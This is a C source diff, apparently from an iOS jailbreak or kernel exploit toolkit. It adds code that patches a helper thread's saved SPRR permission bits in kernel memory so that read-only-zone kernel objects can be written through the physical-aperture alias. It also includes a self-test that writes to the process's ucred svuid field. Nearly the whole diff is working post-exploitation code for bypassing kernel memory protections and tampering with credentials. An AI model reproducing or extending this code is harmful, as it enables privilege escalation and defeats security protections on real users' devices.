@@ -7,6 +7,10 @@
 #include <errno.h>
 #include <string.h>
 #include <sys/sysctl.h>
+#include <sys/resource.h>
+#include <pthread.h>
+#include <mach/mach.h>
+#include <unistd.h>
 
 struct kernel_primitives gPrimitives = { 0 };
 
@@ -14,6 +18,226 @@ struct kernel_primitives gPrimitives = { 0 };
 // SPTM RO-zone objects such as ucred/proc_ro can still be written through their
 // physical-aperture alias. XNU's own pmap_ro_zone_memcpy() uses that same alias.
 static bool gUsePaptWrites = false;
+
+// Per-thread saved SPRR state in the kernel thread_t (from iOS 27.0 24A435
+// context-switch disassembly): [thread+0x1a0] = UPERM, [thread+0x1d8] = PPERM.
+// PPERM bits [8:11] are the selector2 (RO-zone aperture) permission nibble:
+// 0xa = read-only, 0xb = read-write.
+#define PAPT_SAVED_UPERM_OFF      0x1a0ULL
+#define PAPT_SAVED_PPERM_OFF      0x1d8ULL
+#define PAPT_PPERM_NIBBLE_MASK    0xf00ULL
+#define PAPT_PPERM_NIBBLE_RW      0xb00ULL
+#define PAPT_MAX_CHUNKS           64
+
+typedef struct {
+	uint64_t alias;
+	uint64_t kaddr;
+	const void *src;
+	size_t size;
+	int index;
+	int result;
+} PaptChunk;
+
+typedef struct {
+	PaptChunk chunks[PAPT_MAX_CHUNKS];
+	int count;
+	int doLog;
+	int result;
+} PaptRequest;
+
+static pthread_t gPaptHelperThread;
+static int gPaptHelperStarted = 0;
+static uint64_t gPaptHelperKThread = 0;
+static pthread_mutex_t gPaptCallMutex = PTHREAD_MUTEX_INITIALIZER;
+static pthread_mutex_t gPaptStateMutex = PTHREAD_MUTEX_INITIALIZER;
+static pthread_cond_t gPaptReadyCond = PTHREAD_COND_INITIALIZER;
+static pthread_cond_t gPaptReqCond = PTHREAD_COND_INITIALIZER;
+static pthread_cond_t gPaptDoneCond = PTHREAD_COND_INITIALIZER;
+static int gPaptHelperReady = 0;
+static int gPaptReqPending = 0;
+static int gPaptReqDone = 0;
+static PaptRequest gPaptReq;
+
+static int papt_write_raw_direct(uint64_t kaddr, const void *input, size_t size);
+
+// Wait until the idle helper has actually blocked in the kernel, patch its
+// saved PPERM nibble, then verify it stuck across a short settle delay.
+static int papt_patch_helper_pperm(int verbose)
+{
+	if (!gPaptHelperKThread) return -1;
+	for (int attempt = 0; attempt < 10; attempt++) {
+		usleep(2000);
+		uint64_t saved = kread64(gPaptHelperKThread + PAPT_SAVED_PPERM_OFF);
+		uint64_t patched = (saved & ~PAPT_PPERM_NIBBLE_MASK) | PAPT_PPERM_NIBBLE_RW;
+		int wr = 0;
+		if (patched != saved) {
+			wr = papt_write_raw_direct(gPaptHelperKThread + PAPT_SAVED_PPERM_OFF, &patched, 8);
+		}
+		usleep(300);
+		uint64_t after = kread64(gPaptHelperKThread + PAPT_SAVED_PPERM_OFF);
+		if ((after & PAPT_PPERM_NIBBLE_MASK) == PAPT_PPERM_NIBBLE_RW) {
+			if (verbose) {
+				termdiag("papt_dispatch: patch saved=%#llx wanted=%#llx wr=%d readback=%#llx attempt=%d",
+					saved, patched, wr, after, attempt);
+			}
+			return 0;
+		}
+		if (verbose) {
+			termdiag("papt_dispatch: patch retry saved=%#llx wanted=%#llx wr=%d after=%#llx attempt=%d",
+				saved, patched, wr, after, attempt);
+		}
+	}
+	return -1;
+}
+
+// Direct physical-aperture write from the calling thread (no helper dispatch).
+static int papt_write_raw_direct(uint64_t kaddr, const void *input, size_t size)
+{
+	int pr = 0;
+	uint64_t cur = kaddr;
+	size_t left = size;
+	while (left > 0 && pr == 0) {
+		uint64_t pageOff = cur & (vm_real_kernel_page_size - 1);
+		size_t chunk = left;
+		size_t pageLeft = (size_t)(vm_real_kernel_page_size - pageOff);
+		if (chunk > pageLeft) chunk = pageLeft;
+		uint64_t pa = kvtophys(cur);
+		uint64_t alias = pa ? phystokv(pa) : 0;
+		uint64_t dst = alias ? alias : cur;
+		pr = gPrimitives.kwritebuf(dst, (const uint8_t *)input + (cur - kaddr), chunk);
+		cur += chunk;
+		left -= chunk;
+	}
+	return pr;
+}
+
+// Runs requests on the helper thread. The helper is blocked on gPaptReqCond
+// when idle; the caller patches the helper's saved PPERM before waking it so
+// the scheduler restores selector2 with write permission when it switches in.
+static void *papt_helper_main(void *arg)
+{
+	(void)arg;
+	pthread_mutex_lock(&gPaptStateMutex);
+	gPaptHelperReady = 1;
+	pthread_cond_broadcast(&gPaptReadyCond);
+	for (;;) {
+		while (!gPaptReqPending) {
+			pthread_cond_wait(&gPaptReqCond, &gPaptStateMutex);
+		}
+		gPaptReqPending = 0;
+		PaptRequest reqCopy = gPaptReq;
+		pthread_mutex_unlock(&gPaptStateMutex);
+
+		// No diagnostic syscalls here: the first kernel write must happen
+		// before anything can reset the restored PPERM nibble.
+		int pr = 0;
+		for (int i = 0; i < reqCopy.count; i++) {
+			PaptChunk *c = &reqCopy.chunks[i];
+			uint64_t dst = c->alias ? c->alias : c->kaddr;
+			int r = gPrimitives.kwritebuf(dst, c->src, c->size);
+			c->result = r;
+			if (r != 0 && pr == 0) pr = r;
+		}
+
+		pthread_mutex_lock(&gPaptStateMutex);
+		for (int i = 0; i < reqCopy.count; i++) {
+			gPaptReq.chunks[i].result = reqCopy.chunks[i].result;
+		}
+		gPaptReq.result = pr;
+		gPaptReqDone = 1;
+		pthread_cond_broadcast(&gPaptDoneCond);
+	}
+	return NULL;
+}
+
+static void papt_helper_start(void)
+{
+	if (gPaptHelperStarted) return;
+	pthread_mutex_lock(&gPaptCallMutex);
+	if (gPaptHelperStarted) {
+		pthread_mutex_unlock(&gPaptCallMutex);
+		return;
+	}
+	pthread_mutex_lock(&gPaptStateMutex);
+	int err = pthread_create(&gPaptHelperThread, NULL, papt_helper_main, NULL);
+	if (err == 0) {
+		while (!gPaptHelperReady) {
+			pthread_cond_wait(&gPaptReadyCond, &gPaptStateMutex);
+		}
+	}
+	pthread_mutex_unlock(&gPaptStateMutex);
+	if (err != 0) {
+		termdiag("papt_helper: pthread_create failed err=%d", err);
+		pthread_mutex_unlock(&gPaptCallMutex);
+		return;
+	}
+	gPaptHelperStarted = 1;
+
+	mach_port_t helperPort = pthread_mach_thread_np(gPaptHelperThread);
+	mach_port_t mainPort = pthread_mach_thread_np(pthread_self());
+	uint64_t task = task_self();
+	uint64_t kthread = task_get_ipc_port_kobject(task, helperPort);
+	uint64_t kmain = task_get_ipc_port_kobject(task, mainPort);
+	gPaptHelperKThread = kthread;
+	termdiag("papt_helper: task=%#llx helperPort=%u helperThread=%#llx mainPort=%u mainThread=%#llx",
+		task, (unsigned)helperPort, kthread, (unsigned)mainPort, kmain);
+	if (kthread) {
+		for (uint64_t off = 0x180; off <= 0x200; off += 8) {
+			termdiag("papt_helper: sprr[%#llx] helper=%#llx main=%#llx",
+				off, kread64(kthread + off), kmain ? kread64(kmain + off) : 0);
+		}
+		termdiag_dump_translation("papt_helper_thread", kthread);
+		int pr = papt_patch_helper_pperm(1);
+		termdiag("papt_helper: init pperm patch result=%d savedNow=%#llx",
+			pr, kread64(kthread + PAPT_SAVED_PPERM_OFF));
+	} else {
+		termdiag("papt_helper: helper kernel thread lookup failed");
+	}
+	pthread_mutex_unlock(&gPaptCallMutex);
+}
+
+static int papt_dispatch_chunks(PaptRequest *req)
+{
+	if (!gPaptHelperStarted) {
+		// Fallback: direct physical-aperture write from this thread.
+		int pr = 0;
+		for (int i = 0; i < req->count; i++) {
+			PaptChunk *c = &req->chunks[i];
+			uint64_t dst = c->alias ? c->alias : c->kaddr;
+			int r = gPrimitives.kwritebuf(dst, c->src, c->size);
+			req->chunks[i].result = r;
+			if (r != 0 && pr == 0) pr = r;
+		}
+		return pr;
+	}
+	pthread_mutex_lock(&gPaptCallMutex);
+	if (gPaptHelperKThread) {
+		static int patchLogs = 0;
+		int pr = papt_patch_helper_pperm(patchLogs < 12);
+		if (patchLogs < 12) patchLogs++;
+		if (pr != 0) {
+			termdiag("papt_dispatch: pperm patch failed pr=%d", pr);
+		}
+	}
+	pthread_mutex_lock(&gPaptStateMutex);
+	gPaptReq = *req;
+	gPaptReqDone = 0;
+	gPaptReqPending = 1;
+	pthread_cond_broadcast(&gPaptReqCond);
+	while (!gPaptReqDone) {
+		pthread_cond_wait(&gPaptDoneCond, &gPaptStateMutex);
+	}
+	int r = gPaptReq.result;
+	if (req->doLog) {
+		for (int i = 0; i < req->count; i++) {
+			termdiag("papt_write #%d returned pr=%d",
+				gPaptReq.chunks[i].index, gPaptReq.chunks[i].result);
+		}
+	}
+	pthread_mutex_unlock(&gPaptStateMutex);
+	pthread_mutex_unlock(&gPaptCallMutex);
+	return r;
+}
 
 void primitives_set_papt_writes(bool enabled)
 {
@@ -31,40 +255,107 @@ bool primitives_uses_papt_writes(void)
 static int _kwritebuf_papt(uint64_t kaddr, const void *input, size_t size)
 {
 	static int logCount = 0;
-	__block int pr = 0;
+	int pr = 0;
+	bool anyLog = false;
 	termdiag("papt_write: begin kaddr=%#llx size=%zu kwrite=%p vtophys=%p phystokv=%p",
 		kaddr, size, (void *)gPrimitives.kwritebuf,
 		(void *)gPrimitives.vtophys, (void *)gPrimitives.phystokv);
-	enumerate_pages(kaddr, size, vm_real_kernel_page_size, ^bool(uint64_t curKaddr, size_t curSize){
+	if (!gPaptHelperStarted) {
+		// Serialize lazy helper startup with dispatch.
+		papt_helper_start();
+	}
+
+	PaptRequest req;
+	memset(&req, 0, sizeof(req));
+	uint64_t cur = kaddr;
+	size_t left = size;
+	while (left > 0) {
+		if (req.count == PAPT_MAX_CHUNKS) {
+			int r = papt_dispatch_chunks(&req);
+			if (r != 0 && pr == 0) pr = r;
+			req.count = 0;
+			memset(req.chunks, 0, sizeof(req.chunks));
+		}
+		uint64_t pageOff = cur & (vm_real_kernel_page_size - 1);
+		size_t chunk = left;
+		size_t pageLeft = (size_t)(vm_real_kernel_page_size - pageOff);
+		if (chunk > pageLeft) chunk = pageLeft;
+
 		bool logThis = (logCount < 200);
 		int index = logCount + 1;
 		if (logThis) logCount++;
 		errno = 0;
-		uint64_t pa = kvtophys(curKaddr);
+		uint64_t pa = kvtophys(cur);
 		int walkErrno = errno;
 		uint64_t alias = pa ? phystokv(pa) : 0;
 		if (logThis) {
+			anyLog = true;
 			termdiag("papt_write #%d va=%#llx size=%zu pa=%#llx walkErrno=%d alias=%#llx direct_kwrite=%p",
-				index, curKaddr, curSize, pa, walkErrno, alias, (void *)gPrimitives.kwritebuf);
-			termdiag_dump_translation("papt_write_target", curKaddr);
+				index, cur, chunk, pa, walkErrno, alias, (void *)gPrimitives.kwritebuf);
+			termdiag_dump_translation("papt_write_target", cur);
 			if (alias) {
 				termdiag_dump_translation("papt_write_alias", alias);
 			}
 		}
-		if (alias != 0) {
-			pr = gPrimitives.kwritebuf(alias, input + (curKaddr - kaddr), curSize);
-		}
-		else {
-			// Fall back to the primitive's normal virtual write if this address
-			// cannot be translated through the kernel page tables.
-			pr = gPrimitives.kwritebuf(curKaddr, input + (curKaddr - kaddr), curSize);
-		}
-		if (logThis) {
-			termdiag("papt_write #%d returned pr=%d", index, pr);
-		}
-		return pr == 0;
-	});
+		PaptChunk *c = &req.chunks[req.count++];
+		c->alias = alias;
+		c->kaddr = cur;
+		c->src = (const uint8_t *)input + (cur - kaddr);
+		c->size = chunk;
+		c->index = index;
+		c->result = 0;
+		cur += chunk;
+		left -= chunk;
+	}
+	if (req.count) {
+		req.doLog = anyLog;
+		int r = papt_dispatch_chunks(&req);
+		if (r != 0 && pr == 0) pr = r;
+	}
+	termdiag("papt_write: done kaddr=%#llx size=%zu pr=%d", kaddr, size, pr);
 	return pr;
+}
+
+void primitives_pperm_selftest(void)
+{
+	termdiag("pperm_selftest: ENTER helperStarted=%d helperThread=%#llx",
+		gPaptHelperStarted, gPaptHelperKThread);
+	if (!gPaptHelperStarted) {
+		papt_helper_start();
+		termdiag("pperm_selftest: after start helperStarted=%d helperThread=%#llx",
+			gPaptHelperStarted, gPaptHelperKThread);
+	}
+	struct rlimit rl = {0};
+	getrlimit(RLIMIT_NOFILE, &rl);
+	termdiag("pperm_selftest: rlimit_nofile cur=%llu max=%llu",
+		(unsigned long long)rl.rlim_cur, (unsigned long long)rl.rlim_max);
+
+	uint64_t proc = proc_self();
+	uint64_t task = proc_task(proc);
+	uint64_t ucred = proc_ucred(proc);
+	if (!proc || !task || !ucred) {
+		termdiag("pperm_selftest: missing proc=%#llx task=%#llx ucred=%#llx", proc, task, ucred);
+		return;
+	}
+	uint64_t target = ucred + koffsetof(ucred, svuid);
+	uint32_t orig = kread32(target);
+	errno = 0;
+	uint64_t pa = kvtophys(target);
+	int walkErrno = errno;
+	uint64_t alias = pa ? phystokv(pa) : 0;
+	uint32_t aliasVal = alias ? kread32(alias) : 0;
+	termdiag("pperm_selftest: proc=%#llx task=%#llx ucred=%#llx target=%#llx orig=%#x pa=%#llx walkErrno=%d alias=%#llx aliasVal=%#x",
+		proc, task, ucred, target, orig, pa, walkErrno, alias, aliasVal);
+	termdiag_dump_translation("pperm_selftest_target", target);
+	if (alias) termdiag_dump_translation("pperm_selftest_alias", alias);
+
+	uint64_t helperSaved = gPaptHelperKThread ? kread64(gPaptHelperKThread + PAPT_SAVED_PPERM_OFF) : 0;
+	termdiag("pperm_selftest: before write helperSavedPPERM=%#llx", helperSaved);
+	int r = kwrite32(target, orig);
+	uint32_t after = kread32(target);
+	uint64_t helperAfter = gPaptHelperKThread ? kread64(gPaptHelperKThread + PAPT_SAVED_PPERM_OFF) : 0;
+	termdiag("pperm_selftest: kwrite32 same-value returned %d readback=%#x helperSavedAfter=%#llx",
+		r, after, helperAfter);
 }
 
 // Wrappers physical <-> virtual
